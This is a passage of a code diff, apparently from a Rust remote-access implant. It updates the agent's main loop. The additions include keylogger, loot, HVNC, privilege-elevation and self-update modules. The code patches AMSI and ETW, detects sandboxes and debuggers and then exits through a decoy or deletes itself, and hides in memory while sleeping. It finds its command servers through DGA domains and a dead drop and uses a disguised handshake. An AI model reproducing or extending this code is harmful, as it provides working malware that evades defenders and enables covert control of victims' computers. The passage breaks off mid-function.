@@ -1,12 +1,19 @@
 pub mod config;
 pub mod handlers;
+/// Encrypted UDP fast-channel client for HVNC/screen/A-V traffic.
+pub mod fastchan;
+pub mod media;
 pub mod scripting;
 pub mod pivot;
 pub mod injection;
 pub mod keylogger;
+pub mod loot;
+pub mod staging;
 pub mod evasion;
 pub mod jobs;
 pub mod inmem;
+#[cfg(target_os = "linux")]
+pub mod memfd;
 pub mod migrate;
 pub mod artifacts;
 pub mod persistence;
@@ -15,6 +22,17 @@ pub mod fallback;
 pub mod syscalls;
 pub mod hibernation;
 pub mod dga;
+pub mod deps;
+//: lifecycle controls, self-defense, UAC elevation
+pub mod lifecycle;
+pub mod selfdefense;
+pub mod elevation;
+pub mod identity;
+pub mod deaddrop;
+pub mod self_update;
+pub mod pty;
+pub mod stream;
+pub mod input;
 
 use tokio::sync::mpsc;
 use std::sync::{Arc, Mutex};
@@ -53,6 +71,28 @@ enum SleepMaskKind {
     Ekko,
 }
 
+/// Install the debug-logging stack for a `--debug` agent build: the
+/// rotating JSON-lines debug log at <data_dir>/logs/agent-debug.log with
+/// tracing events bridged in (DebugLogMakeWriter) and log-crate records
+/// (rustls handshake entries, reqwest, ...) routed through the log
+/// bridge. Console-subsystem builds additionally tee tracing to stderr;
+/// GUI builds are file-only. Callers gate on config.debug; safe to call
+/// once per process (a second install is ignored).
+pub fn init_debug_logging() {
+    let log_dir = identity::data_dir().join(aes_str!("logs").as_str());
+    if let Err(e) = crate::logging::init_debug_file(&log_dir) {
+        eprintln!("[!] debug log init failed ({}): {}", log_dir.display(), e);
+    }
+    let tee_console = cfg!(any(not(target_os = "windows"), feature = "console-subsystem"));
+    let _ = tracing_subscriber::fmt()
+        .with_writer(crate::logging::DebugLogMakeWriter::new(tee_console))
+        .with_ansi(false)
+        .with_max_level(tracing::Level::DEBUG)
+        .try_init();
+    crate::logging::init_log_bridge();
+    crate::logging::debug_print_stdout("agent debug logging active");
+}
+
 /// Map a build-time `sleep_mask` value to its masking strategy. Unknown
 /// spellings fail safe toward maximum masking (Ekko).
 fn classify_sleep_mask(value: &str) -> SleepMaskKind {
@@ -69,9 +109,32 @@ async fn sleep_with_mask(config: C2Config, duration: std::time::Duration) -> C2C
     let mask_kind = classify_sleep_mask(&config.sleep_mask);
     // "plain"/"none": operator explicitly disabled sleep obfuscation at
     // build time - plain sleep, no config encryption, no stack/PE masking.
+    // The string vault (heap_encrypt) still applies: it is data-at-rest
+    // masking, independent of the sleep engine.
     if mask_kind == SleepMaskKind::Plain {
         return tokio::task::spawn_blocking(move || {
+            #[cfg(target_os = "windows")]
+            let heap_vault: Option<([u8; 32], [u8; 12])> = if config.heap_encrypt {
+                let mut hk = [0u8; 32];
+                let mut hn = [0u8; 12];
+                OsRng.fill_bytes(&mut hk);
+                OsRng.fill_bytes(&mut hn);
+                let _sealed = crate::strcrypt_rt::seal_cache(&hk, &hn);
+                Some((hk, hn))
+            } else {
+                None
+            };
+            #[cfg(not(target_os = "windows"))]
+            let heap_vault: Option<([u8; 32], [u8; 12])> = {
+                let _ = config.heap_encrypt;
+                None
+            };
             std::thread::sleep(duration);
+            if let Some((mut hk, mut hn)) = heap_vault {
+                let _opened = crate::strcrypt_rt::open_cache(&hk, &hn);
+                hk.zeroize();
+                hn.zeroize();
+            }
             config
         }).await.unwrap_or_else(|_| crate::agent::config::load());
     }
@@ -137,57 +200,53 @@ async fn sleep_with_mask(config: C2Config, duration: std::time::Duration) -> C2C
         // the thread's stack will find the key material and decrypt the config.
         drop(cipher);
         
-        // 2. Sleep with stack spoofing.
+        // 2. Sleep with masking.
         //
-        // DESIGN NOTE: We intentionally do NOT suspend threads or encrypt
-        // the process heap here. The agent runs on a multi-threaded Tokio
-        // runtime whose worker threads service I/O completions, timers, and
-        // the task scheduler. Suspending them (even briefly) can deadlock
-        // the runtime if a worker holds an internal scheduler lock, and
-        // breaks active pivot listeners, proxy tunnels, and HTTP polling.
+        // The C2Config JSON stays AES-256-GCM encrypted for the whole
+        // window (done above). Two ORTHOGONAL build flags then control the
+        // rest:
         //
-        // ekko_sleep handles the sleep with three additional protections
-        // beyond a plain Sleep():
+        // - heap_encrypt=true (Windows): STRING-VAULT mask. Every cached
+        // plaintext string (the aes_str! decrypt_cached statics - command
+        // names, error text, resolved DLL names) is AES-256 encrypted in
+        // place for the window, on top of whichever sleep engine the
+        // build selected. No thread is ever suspended and the process
+        // heap is never walked: both historical designs that did so
+        // failed in the field - resuming Tokio workers against a
+        // ciphertext-resident heap killed the process within a few
+        // cycles, and suspending every thread across the whole window
+        // wedged it (a suspended thread never came back; the agent then
+        // ignores every command while its socket stays ESTABLISHED).
+        // Decrypt calls from other threads spin until the vault reopens.
+        // - sleep_mask selects the engine: plain sleep, fiber stack spoof,
+        // or full Ekko:
+        // Gap 1 - PE header erasure for the sleep duration (restored
+        // on wakeup), stripping magic/timestamp/EntryPoint signatures.
+        // Gap 3 - Timer-queue wake: no agent code runs on the timer
+        // thread (SetEvent is the callback).
+        // Gap 4 - Fiber stack spoof: the sleeping thread parks in a
+        // clean fiber blocked on the wake event; stack walkers see
+        // only ntdll!NtWaitForSingleObject.
         //
-        //   Gap 1 - PE header erasure: The MZ/PE header region is zeroed
-        //     for the duration of the sleep and restored on wakeup. This
-        //     strips field-value signatures (magic, timestamp, EntryPoint
-        //     RVA) that memory scanners match without touching executed code.
-        //
-        //   Gap 3 - Timer-thread dispatch: The wake signal comes from a
-        //     Windows timer-pool thread via CreateTimerQueueTimer; no agent
-        //     code runs on the timer thread (SetEvent is used directly as
-        //     the callback so the thread's entire stack is ntdll/kernel32).
-        //
-        //   Gap 4 - Fiber stack spoof: The sleeping thread converts to a
-        //     fiber and parks inside a clean fiber blocked on the wake event.
-        //     Stack walkers see only ntdll!NtWaitForSingleObject -
-        //     no unbacked agent frames during sleep.
-        //
-        // The C2Config JSON is already AES-256-GCM encrypted above (Gap 1
-        // for data). Full .text content encryption is deferred to reflective-
-        // load deployments (see docs/evasion.md).
-
-        // Opt-in heap encryption for the sleep window (build flag
-        // heap_encrypt). The walk runs on this blocking thread without
-        // suspending the Tokio runtime; on failure we simply sleep without
-        // it rather than skipping the sleep.
+        // Full .text content encryption is deferred to reflective-load
+        // deployments (see docs/evasion.md).
         #[cfg(target_os = "windows")]
-        let heap_key: Option<([u8; 32], [u8; 12])> = if heap_encrypt_flag {
+        let heap_vault: Option<([u8; 32], [u8; 12])> = if heap_encrypt_flag {
             let mut hk = [0u8; 32];
             let mut hn = [0u8; 12];
             OsRng.fill_bytes(&mut hk);
             OsRng.fill_bytes(&mut hn);
-            match evasion::encrypt_heap_aes256gcm(&hk, &hn) {
-                Ok(_) => Some((hk, hn)),
-                Err(_) => None,
-            }
+            let _sealed = crate::strcrypt_rt::seal_cache(&hk, &hn);
+            Some((hk, hn))
         } else {
             None
         };
-        // Flag is only consumed by the Windows heap walk above.
         #[cfg(not(target_os = "windows"))]
-        let _ = heap_encrypt_flag;
+        let heap_vault: Option<([u8; 32], [u8; 12])> = {
+            // The string vault is Windows-only; the flag is inert elsewhere.
+            let _ = heap_encrypt_flag;
+            None
+        };
 
         if !stack_spoof_flag {
             // Build flag stack_spoof=false: config stays AES-encrypted
@@ -201,9 +260,10 @@ async fn sleep_with_mask(config: C2Config, duration: std::time::Duration) -> C2C
             evasion::ekko_sleep(sleep_ms);
         }
 
-        #[cfg(target_os = "windows")]
-        if let Some((hk, hn)) = heap_key {
-            let _ = evasion::decrypt_heap_aes256gcm(&hk, &hn);
+        if let Some((mut hk, mut hn)) = heap_vault {
+            let _opened = crate::strcrypt_rt::open_cache(&hk, &hn);
+            hk.zeroize();
+            hn.zeroize();
         }
 
         // 3. Decrypt config
@@ -272,10 +332,20 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
             *s = format!("{}", info);
             // Truncate to prevent memory bloat from large panic payloads
             s.truncate(512);
+            // Error sink: always the in-memory ring; the log file only
+            // while the errorsink dep is active.
+            crate::logging::log_error_event(&aes_str!("agent-core"), &s.clone());
         }
     }));
 
     let mut config = config::load();
+
+    // Fail-fast environment validation for the structured logger
+    // (RCM_LOG_*) and the dependency system (RCM_DEP_*). Both default to
+    // safe values when unset; invalid values stop the agent with a clear
+    // message instead of failing mid-operation.
+    crate::logging::init_from_env().map_err(|e| format!("logging config: {}", e))?;
+    deps::init_from_env().map_err(|e| format!("deps config: {}", e))?;
 
     // Fail fast on a build whose fallback endpoints disagree with the
     // embedded transport (e.g. an HTTP build with TCP-only fallbacks):
@@ -292,7 +362,13 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
 
     if !config.debug {
         // UPDATE PATH HERE: self::evasion or just evasion
-        if evasion::is_virtualized() { evasion::run_decoy(); }
+        // Every sandbox trip is recorded with its reason to
+        // ./data/logs/agent-selfdefense.log before the policy executes, so
+        // a default (non --allow-vm) build dying on a VM no longer looks
+        // like an unexplained crash to the operator.
+        if let Some(reason) = evasion::virtualization_reason() {
+            evasion::run_decoy(&config, &format!("{}: {}", aes_str!("virtualized"), reason));
+        }
 
         // Parent process validation (T1134.004 awareness).
         // If valid_parents is non-empty in the build config and the agent's
@@ -300,16 +376,20 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
         // spawn context - likely a sandbox or analyst double-click.
         // run_decoy() exits after printing a plausible error so the process
         // tree tells analysts nothing interesting.
-        if evasion::is_bad_parent(&config.valid_parents) { evasion::run_decoy(); }
+        if let Some(parent) = evasion::bad_parent_violation(&config.valid_parents) {
+            evasion::run_decoy(&config, &format!("{}: {}", aes_str!("parent not in valid_parents allowlist"), parent));
+        }
 
         // Build-time execution guardrails (target lock-in): domain,
         // hostname, active-hours window, no-root/SYSTEM. A trip uses the
         // same decoy exit as the VM check - nothing is printed on
         // non-debug builds (OPSEC).
-        if evasion::guardrail_violation(&config).is_some() { evasion::run_decoy(); }
+        if let Some(reason) = evasion::guardrail_violation(&config) {
+            evasion::run_decoy(&config, &format!("{}: {}", aes_str!("guardrail"), reason));
+        }
     } else if let Some(reason) = evasion::guardrail_violation(&config) {
         // Debug builds keep running but say which rail tripped.
-        println!("{}: {}", aes_str!("[!] Guardrail tripped (debug - continuing)"), reason);
+        crate::debug_println!("{}: {}", aes_str!("[!] Guardrail tripped (debug - continuing)"), reason);
     }
 
     // Build-time evasion flag: patch AMSI/ETW at startup (default true)
@@ -318,14 +398,61 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
     #[cfg(target_os = "windows")]
     if config.patch_amsi_etw {
         match evasion::patch_amsi() {
-            Ok(m)  => if config.debug { println!("{}", m); },
-            Err(e) => if config.debug { println!("{}: {}", aes_str!("[-] AMSI patch failed"), e); },
+            Ok(m)  => if config.debug { crate::debug_println!("{}", m); },
+            Err(e) => if config.debug { crate::debug_println!("{}: {}", aes_str!("[-] AMSI patch failed"), e); },
         }
         match evasion::patch_etw() {
-            Ok(m)  => if config.debug { println!("{}", m); },
-            Err(e) => if config.debug { println!("{}: {}", aes_str!("[-] ETW patch failed"), e); },
+            Ok(m)  => if config.debug { crate::debug_println!("{}", m); },
+            Err(e) => if config.debug { crate::debug_println!("{}: {}", aes_str!("[-] ETW patch failed"), e); },
         }
     }
+
+    // ── A6 lifecycle startup (docs/lifecycle.md; feat/a6-evasion-life) ──
+    // Env-driven features, parsed once with fail-fast validation: a
+    // malformed RCM_* value aborts startup naming the offending variable.
+    let lifecycle_cfg = match selfdefense::lifecycle_config() {
+        Ok(c) => c,
+        Err(e) => return Err(format!("{}: {}", aes_str!("lifecycle config"), e).into()),
+    };
+
+    // Anti-debug battery (opt-in, RCM_ANTI_DEBUG=1): on detection either
+    // self-delete (opt-in, RCM_SELF_DELETE_ON_DETECTION=1) or decoy exit.
+    if lifecycle_cfg.anti_debug_battery {
+        let report = evasion::anti_debug_battery();
+        if report.detected() {
+            if config.debug { crate::debug_eprintln!("{} {}", aes_str!("[!] anti-debug battery tripped:"), report.summary()); }
+            if evasion::should_self_delete(true, lifecycle_cfg.self_delete_on_detection) {
+                evasion::self_delete();
+            }
+            evasion::run_decoy(&config, &format!("{}: {}", aes_str!("anti-debug battery"), report.summary()));
+        }
+    }
+
+    // Startup DPI awareness (Windows; no-op elsewhere): Per-Monitor-V2,
+    // best-effort fallback to SetProcessDPIAware.
+    let _ = lifecycle::set_dpi_awareness();
+
+    // Single-instance gate with relaunch-retry window (RCM_SINGLE_INSTANCE,
+    // default on). A duplicate instance exits quietly; a primitive failure
+    // degrades to "no gate" instead of killing the agent.
+    let _gate_guard = match selfdefense::acquire_single_instance(lifecycle_cfg, &config.build_id) {
+        Ok(selfdefense::GateStartup::Held(g)) => Some(g),
+        Ok(selfdefense::GateStartup::Disabled) => None,
+        Ok(selfdefense::GateStartup::DuplicateInstance) => {
+            if config.debug { crate::debug_eprintln!("{}", aes_str!("[*] another instance holds the gate - exiting")); }
+            return Ok(());
+        }
+        Err(e) => {
+            if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] single-instance gate failed"), e); }
+            None
+        }
+    };
+
+    // Env-armed dormancy (RCM_DORMANCY_UNTIL): no C2 contact until then.
+    if let Some(ts) = lifecycle_cfg.dormancy_until {
+        lifecycle::dormancy::set(ts, lifecycle_cfg.dormancy_wake_file.clone());
+    }
+    // ── end A6 ─────────────────────────────────────────────────────────
 
     let hwid = utils::get_persistent_id();
     let exe_id = utils::generate_exe_id(&config.hash_salt);
@@ -354,7 +481,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
     let verify_key = VerifyingKey::from_bytes(&pub_bytes)?;
 
     if config.debug {
-        println!("{}: {}", aes_str!("[*] Client Started. ID"), hwid);
+        crate::debug_println!("{}: {}", aes_str!("[*] Client Started. ID"), hwid);
     }
 
     // ── Hibernation mode dispatch ──────────────────────────────────────
@@ -375,6 +502,11 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
     // ── TCP/TLS/Pipe Transport Mode ────────────────────────────────────
     let mut fb_mgr = fallback::FallbackManager::from_config(&config);
     let mut connect_failures: u32 = 0;
+    // per-machine enrollment identity (off unless configured), the
+    // optional country/region hello tag, and dead-drop cadence state.
+    let identity = identity::load(&config);
+    let country_tag = resolve_country(&config);
+    let mut last_dead_drop = std::time::Instant::now() - std::time::Duration::from_secs(3600);
     // Signed-command replay guard. Lives outside the connection scope so a
     // reconnect does not reset it and reopen the replay window for commands
     // already executed on a previous session.
@@ -388,6 +520,10 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
     let (tx, mut outbox_rx) = mpsc::channel::<Vec<u8>>(100);
     let (sink_tx, sink_rx) = tokio::sync::watch::channel::<Option<mpsc::Sender<Vec<u8>>>>(None);
     let pivot_mgr = Arc::new(tokio::sync::Mutex::new(PivotManager::new(tx.clone())));
+
+    // Dependency system: verify key (manifest verification), outbound
+    // channel (dep_event ledger) and shared engine (dynamic fn layer).
+    deps::wire_session(&verify_key, tx.clone());
     {
         let mut sink_rx = sink_rx.clone();
         let debug = config.debug;
@@ -429,7 +565,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                                 Some(d) => {
                                     if buf.len() >= MAX_BUFFERED {
                                         buf.pop_front();
-                                        if debug { eprintln!("{}", aes_str!("[-] Outbound buffer full - dropped oldest message")); }
+                                        if debug { crate::debug_eprintln!("{}", aes_str!("[-] Outbound buffer full - dropped oldest message")); }
                                     }
                                     buf.push_back(d);
                                 }
@@ -444,11 +580,20 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
     }
 
     loop {
+        // dormancy - suspend ALL tasking/network until the deadline or
+        // wake event; the kill date stays enforced while parked.
+        lifecycle::dormancy::park_if_dormant(config.kill_date).await;
+
         // DGA domains rotate per time window (docs/fallback.md); check the
         // rollover on every connection attempt so a long-running agent does
         // not beacon yesterday's domains forever.
         if fb_mgr.rotate_dga_if_window_changed(&config) && config.debug {
-            eprintln!("{}", aes_str!("[*] DGA window rolled - endpoint list rotated"));
+            crate::debug_eprintln!("{}", aes_str!("[*] DGA window rolled - endpoint list rotated"));
+        }
+        // after repeated failures of every embedded endpoint, re-resolve
+        // backup C2s from the configured dead drop (cadence-limited).
+        if connect_failures >= 3 {
+            maybe_resolve_dead_drop(&config, &mut fb_mgr, &mut last_dead_drop, config.debug).await;
         }
         // Select endpoint from fallback manager
         let resolved = match fb_mgr.next_endpoint(&config) {
@@ -469,7 +614,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
         ep_config.proxy = resolved.proxy.clone();
 
         if config.debug {
-            eprintln!("{}: {}:{} ({:?})", aes_str!("[*] Trying endpoint"), resolved.host, resolved.port, resolved.transport);
+            crate::debug_eprintln!("{}: {}:{} ({:?})", aes_str!("[*] Trying endpoint"), resolved.host, resolved.port, resolved.transport);
         }
 
         let transport = ClientTransport::new(&ep_config);
@@ -478,7 +623,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
         if let Err(ref e) = stream_result {
             fb_mgr.record_failure(ep_index);
             if config.debug {
-                eprintln!("{} ({}:{}): {}", aes_str!("[-] Connection Failed"), resolved.host, resolved.port, e);
+                crate::debug_eprintln!("{} ({}:{}): {}", aes_str!("[-] Connection Failed"), resolved.host, resolved.port, e);
             }
             let base_delay = std::cmp::min(5u64 * 2u64.saturating_pow(connect_failures), 300);
             let jitter = rand::thread_rng().gen_range(0..=base_delay / 2);
@@ -497,30 +642,20 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
             let (cmd_tx, mut cmd_rx) = mpsc::channel::<SecuredCommand>(100);
 
             let job_mgr = JobManager::new_shared(tx.clone());
-            let _ = sink_tx.send(Some(conn_tx));
 
-            // 1. Writer Task (Handshake Logic)
-            let active_profile_tx = config.profile.clone();
+            // Handshake traffic always uses the default profile; the
+            // malleable profile only applies to post-handshake traffic.
             let handshake_profile = MalleableProfile::default();
 
-            tokio::spawn(async move {
-                let mut handshake_sent = false;
-
-                while let Some(data) = conn_rx.recv().await {
-                    let profile_to_use = if !handshake_sent {
-                        &handshake_profile
-                    } else {
-                        &active_profile_tx
-                    };
-
-                    if DataMolder::send(&mut writer, &data, profile_to_use).await.is_err() { 
-                        break; 
-                    }
-                    handshake_sent = true;
-                }
-            });
-
-            // 2. Handshake Payload
+            // 1. ClientHello goes on the wire DIRECTLY, not through the
+            // persistent outbound queue. That queue holds module output
+            // buffered during outages (e.g. HVNC capture frames, which
+            // keep producing across reconnects); routing the hello
+            // through it let buffered frames race ahead of the handshake
+            // and become the first frame on the new connection. The
+            // server rightfully drops a connection whose first frame is
+            // not a ClientHello, which wedged the agent into a tight
+            // reconnect loop forever (reconnect storm, C2 unreachable).
             let reg_ts = chrono::Utc::now().to_rfc3339();
             let auth_hmac = compute_auth_hmac(&config.challenge_key, &config.build_id, &exe_id, &reg_ts);
             let hello = ClientHello {
@@ -534,21 +669,36 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                 interfaces: crate::utils::get_network_interfaces(),
                 hibernation_mode: false,
                 task_batch_size: config.task_batch_size,
+                dep_report: deps::checkin_report(),
+                country: country_tag.clone(),
+                enroll_pubkey: identity.as_ref().map(|i| i.pubkey_b64()).unwrap_or_default(),
+                enroll_sig: String::new(),
             };
-            if let Ok(j) = serde_json::to_vec(&hello) { let _ = tx.send(j).await; }
+            match serde_json::to_vec(&hello) {
+                Ok(j) => {
+                    if DataMolder::send(&mut writer, &j, &handshake_profile).await.is_err() {
+                        if config.debug { crate::debug_eprintln!("{}", aes_str!("[-] Failed to send hello to server")); }
+                        let _ = sink_tx.send(None);
+                        continue;
+                    }
+                }
+                Err(_) => continue,
+            }
+
+            // The handshake completes only after the challenge and
+            // enrollment exchanges below finish; the per-connection sink
+            // that lets the dispatcher drain buffered module output into
+            // this connection is installed at that point, never before.
 
             // 2b. Handle challenge-response if challenge_key is configured
             if !config.challenge_key.is_empty() {
-                // Small delay to let the writer task flush the hello
-                tokio::time::sleep(std::time::Duration::from_millis(100)).await;
-
                 // Read next message from server. Could be a challenge (new server)
                 // or a regular command (old server without challenge support).
-                let handshake_profile = crate::common::MalleableProfile::default();
                 let first_msg = match DataMolder::recv(&mut reader, &handshake_profile).await {
                     Ok(b) => b,
                     Err(_) => {
-                        if config.debug { eprintln!("{}", aes_str!("[-] Failed to receive from server")); }
+                        if config.debug { crate::debug_eprintln!("{}", aes_str!("[-] Failed to receive from server")); }
+                        let _ = sink_tx.send(None);
                         continue;
                     }
                 };
@@ -566,7 +716,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                     };
                     let sig = ed25519_dalek::Signature::from_bytes(&sig_arr);
                     if verify_key.verify(challenge.nonce.as_bytes(), &sig).is_err() {
-                        if config.debug { eprintln!("{}", aes_str!("[-] Server proof failed — aborting")); }
+                        if config.debug { crate::debug_eprintln!("{}", aes_str!("[-] Server proof failed — aborting")); }
                         continue;
                     }
 
@@ -589,9 +739,16 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                     let result = BASE64.encode(mac.finalize().into_bytes());
 
                     let response = crate::common::HandshakeResponse { hmac: result };
-                    if let Ok(resp_data) = serde_json::to_vec(&response) {
-                        let _ = tx.send(resp_data).await;
-                        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+                    match serde_json::to_vec(&response) {
+                        Ok(resp_data) => {
+                            // Direct on the wire: must precede any queued
+                            // module output or the server drops the session.
+                            if DataMolder::send(&mut writer, &resp_data, &handshake_profile).await.is_err() {
+                                let _ = sink_tx.send(None);
+                                continue;
+                            }
+                        }
+                        Err(_) => continue,
                     }
                 }
                 // If it's not a challenge (old server), the data is a command.
@@ -599,6 +756,80 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                 // This is acceptable: the first command on an old server is typically
                 // an auto-recon that will be re-sent on the next check-in cycle.
             }
+
+            // 2c. Enrollment challenge: only sent by servers that saw an
+            // enroll_pubkey in the hello. Old servers send nothing here; the
+            // bounded wait consumes (and drops) their first command - the
+            // same documented tradeoff as 2b.
+            if let Some(id) = &identity {
+                let read = tokio::time::timeout(
+                    std::time::Duration::from_secs(5),
+                    DataMolder::recv(&mut reader, &handshake_profile),
+                ).await;
+                if let Ok(Ok(msg)) = read {
+                    if let Ok(ch) = serde_json::from_slice::<crate::common::EnrollChallenge>(&msg) {
+                        match id.sign_enrollment(&ch.nonce, &config.build_id) {
+                            Ok(sig) => {
+                                let resp = crate::common::EnrollResponse {
+                                    pubkey: id.pubkey_b64(),
+                                    signature: sig,
+                                };
+                                match serde_json::to_vec(&resp) {
+                                    Ok(data) => {
+                                        // Direct on the wire, same as the
+                                        // hello and the challenge response.
+                                        if DataMolder::send(&mut writer, &data, &handshake_profile).await.is_err() {
+                                            let _ = sink_tx.send(None);
+                                            continue;
+                                        }
+                                    }
+                                    Err(_) => continue,
+                                }
+                            }
+                            Err(_) => { continue; }
+                        }
+                    }
+                }
+            }
+
+            // Handshake complete: install the per-connection sink so the
+            // dispatcher drains outage-buffered output and live module
+            // traffic into this connection, then run the post-handshake
+            // writer. Everything from here on uses the active profile.
+            let _ = sink_tx.send(Some(conn_tx));
+            let active_profile_tx = config.profile.clone();
+            let dbg_w = config.debug;
+            tokio::spawn(async move {
+                while let Some(data) = conn_rx.recv().await {
+                    if let Err(e) = DataMolder::send(&mut writer, &data, &active_profile_tx).await {
+                        if dbg_w {
+                            crate::debug_eprintln!("{}: {}", aes_str!("[conn] writer send error"), e);
+                        }
+                        break;
+                    }
+                }
+            });
+
+            // Application heartbeat: a tiny wire frame every 25 s so the
+            // server can tell a live idle agent from a wedged or half-open
+            // connection (last_seen only moves on wire traffic; agents send
+            // nothing when idle, so without this the panel's dead-session
+            // pruning cannot distinguish "healthy + idle" from "dead").
+            // Scoped to this connection: aborted when the session drops so
+            // outage buffering is never filled with stale heartbeats.
+            let hb_tx = tx.clone();
+            let mut hb_task = tokio::spawn(async move {
+                loop {
+                    tokio::time::sleep(std::time::Duration::from_secs(25)).await;
+                    if hb_tx.send(br#"{\"rcm_hb\":1}"#.to_vec()).await.is_err() {
+                        break;
+                    }
+                }
+            });
+
+            // deliver any pending self-update status report now that the
+            // session is up (see self_update::send_pending_report).
+            self_update::send_pending_report(&tx).await;
 
             // 3. Reader Task
             let active_profile_rx = config.profile.clone();
@@ -608,7 +839,12 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                 loop {
                     let buf = match DataMolder::recv(&mut reader, &active_profile_rx).await {
                         Ok(b) => b,
-                        Err(_) => break,
+                        Err(e) => {
+                            if config.debug {
+                                crate::debug_eprintln!("{}: {}", aes_str!("[conn] reader recv error"), e);
+                            }
+                            break;
+                        }
                     };
 
                     if let Ok(frame) = serde_json::from_slice::<PivotFrame>(&buf) {
@@ -641,8 +877,8 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                     let result = cascade_mgr.lock().await.start_agent_listener(port).await;
                     if debug {
                         match result {
-                            Ok(msg) => eprintln!("{}: {}", aes_str!("[Pivot] Auto-cascade"), msg),
-                            Err(e) => eprintln!("{}: {}", aes_str!("[Pivot] Auto-cascade failed"), e),
+                            Ok(msg) => crate::debug_eprintln!("{}: {}", aes_str!("[Pivot] Auto-cascade"), msg),
+                            Err(e) => crate::debug_eprintln!("{}: {}", aes_str!("[Pivot] Auto-cascade failed"), e),
                         }
                     }
                 });
@@ -669,6 +905,8 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
                         c2_host: ep_config.c2_host.clone(),
                         tx: tx.clone(),
                         pivot_mgr: pivot_mgr.clone(),
+                        verify_key,
+                        build_id: ep_config.build_id.clone(),
                     };
 
                     match handlers::dispatch(&ctx, msg).await {
@@ -698,6 +936,7 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
 
             // Connection is down: park the dispatcher (it buffers output
             // for the next connection instead of dropping it).
+            hb_task.abort();
             let _ = sink_tx.send(None);
         }
 
@@ -710,8 +949,16 @@ pub async fn run() -> Result<(), Box<dyn std::error::Error>> {
             let jitter_ms = if safe_max > 0 {
                 rand::thread_rng().gen_range(safe_min..=safe_max) as u64
             } else { 0 };
-            
-            let sleep_duration = std::time::Duration::from_millis(base_ms + jitter_ms);
+
+            // Config percentage jitter (agent.jitter_min_pct/jitter_max_pct)
+            // widens the sleep ON TOP of the builder-baked ms jitter;
+            // 0/0 (the default) adds nothing.
+            let (pct_min, pct_max) = crate::config::config().agent.jitter_pct_bounds_ms(base_ms);
+            let pct_jitter_ms = if pct_max > 0 {
+                rand::thread_rng().gen_range(pct_min..=pct_max)
+            } else { 0 };
+
+            let sleep_duration = std::time::Duration::from_millis(base_ms + jitter_ms + pct_jitter_ms);
 
             config = sleep_with_mask(config, sleep_duration).await;
         } else {
@@ -759,6 +1006,9 @@ async fn run_http_mode(
     let pivot_mgr = Arc::new(tokio::sync::Mutex::new(PivotManager::new(tx.clone())));
     let job_mgr = JobManager::new_shared(tx.clone());
 
+    // Dependency system: verify key, outbound channel, shared engine.
+    deps::wire_session(&verify_key, tx.clone());
+
     // Auto-cascade pivot listener for HTTP mode. Semantics are identical to
     // TCP/TLS mode: the listener is raw TCP regardless of the upstream
     // transport, and it survives re-registration because the manager and
@@ -770,8 +1020,8 @@ async fn run_http_mode(
             let result = cascade_mgr.lock().await.start_agent_listener(port).await;
             if debug {
                 match result {
-                    Ok(msg) => eprintln!("{}: {}", aes_str!("[HTTP Pivot] Auto-cascade"), msg),
-                    Err(e) => eprintln!("{}: {}", aes_str!("[HTTP Pivot] Auto-cascade failed"), e),
+                    Ok(msg) => crate::debug_eprintln!("{}: {}", aes_str!("[HTTP Pivot] Auto-cascade"), msg),
+                    Err(e) => crate::debug_eprintln!("{}: {}", aes_str!("[HTTP Pivot] Auto-cascade failed"), e),
                 }
             }
         });
@@ -787,13 +1037,22 @@ async fn run_http_mode(
     // Profile URI rotator shared by poll/result/pivot posts.
     let mut uris = http_transport::UriRotator::new();
     let mut reg_attempts: u32 = 0;
+    // per-machine enrollment identity (off unless configured), the
+    // optional country/region hello tag, and dead-drop cadence state.
+    let identity = identity::load(&config);
+    let country_tag = resolve_country(&config);
+    let mut last_dead_drop = std::time::Instant::now() - std::time::Duration::from_secs(3600);
 
     'session: loop {
+        // dormancy - no registration/polling while dormant (kill date
+        // stays enforced while parked).
+        lifecycle::dormancy::park_if_dormant(config.kill_date).await;
+
         // ── Registration phase ─────────────────────────────────────────
         let (client, base, token, initial_cmds, active_host, ep_idx, ep_profile) = loop {
             // DGA domains rotate per time window; check on every attempt.
             if fb_mgr.rotate_dga_if_window_changed(&config) && config.debug {
-                eprintln!("{}", aes_str!("[*] DGA window rolled - endpoint list rotated"));
+                crate::debug_eprintln!("{}", aes_str!("[*] DGA window rolled - endpoint list rotated"));
             }
             let resolved = match fb_mgr.next_endpoint(&config) {
                 Some(ep) => ep,
@@ -811,18 +1070,26 @@ async fn run_http_mode(
             ep_config.profile = resolved.profile.clone();
             ep_config.proxy = resolved.proxy.clone();
 
-            if config.debug { eprintln!("{}: {}:{}", aes_str!("[*] HTTP: trying"), resolved.host, resolved.port); }
+            if config.debug { crate::debug_eprintln!("{}: {}:{}", aes_str!("[*] HTTP: trying"), resolved.host, resolved.port); }
 
             let c = match http_transport::build_client(&ep_config) {
                 Ok(c) => c,
                 Err(e) => {
                     fb_mgr.record_failure(ep_idx);
-                    if config.debug { eprintln!("{}: {}", aes_str!("[-] Client build failed"), e); }
+                    if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Client build failed"), e); }
                     tokio::time::sleep(std::time::Duration::from_secs(5)).await;
                     continue;
                 }
             };
             let b = http_transport::base_url(&ep_config);
+
+            // enrollment: fetch a challenge nonce and sign it before
+            // registering. Old servers without the endpoint yield no
